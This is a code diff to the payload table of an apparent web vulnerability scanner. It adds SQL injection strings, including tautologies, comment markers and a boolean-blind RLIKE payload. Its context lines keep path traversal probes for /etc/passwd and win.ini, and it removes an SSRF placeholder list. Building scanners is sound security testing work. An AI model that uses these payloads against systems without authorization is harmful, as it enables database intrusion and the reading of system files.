@@ -8,16 +8,22 @@ PAYLOADS = {
         "\"", 
         "`", 
         "');", 
-        "--", 
-        " OR 1=1 --", 
-        "' OR '1'='1"
+        "--",
+        "#",
+        "/*",
+        "' OR 1=1 --", 
+        "' OR '1'='1",
+        "') OR ('1'='1--"
     ],
 
     # Payloads for boolean-based blind SQLi detection.
     "sqli_boolean": [
         {"true": "' OR 1=1--", "false": "' OR 1=2--"},
         {"true": " OR 1=1--", "false": " OR 1=2--"},
-        {"true": "') OR ('1'='1", "false": "') OR ('1'='2"}
+        {"true": "') OR ('1'='1", "false": "') OR ('1'='2"},
+        {"true": "' AND 'x'='x", "false": "' AND 'x'='y"},
+        {"true": " AND 1=1", "false": " AND 1=2"},
+        {"true": "' RLIKE (SELECT (CASE WHEN (1=1) THEN 1 ELSE 0x28 END)) --", "false": "' RLIKE (SELECT (CASE WHEN (1=2) THEN 1 ELSE 0x28 END)) --"}
     ],
 
     # Payloads designed to cause a time delay if the query is executed.
@@ -56,12 +62,6 @@ PAYLOADS = {
         "../../../../etc/passwd",
         "..\\..\\..\\..\\windows\\win.ini",
         "/etc/hosts"
-    ],
-    
-    # Placeholder for OOB SSRF payloads. {oob_url} is replaced dynamically by the scanner.
-    "ssrf": [
-        "http://{oob_url}",
-        "https://{oob_url}"
     ]
 }
 
@@ -71,5 +71,4 @@ def generate_stored_xss_probe() -> str:
     The probe is designed to be easily searchable in HTML content and is
     unlikely to be sanitized by basic filters.
     """
-    # Using a simple but unique format that is unlikely to be escaped
     return f"AWAVS_STORED_XSS_PROBE_{uuid.uuid4().hex}"
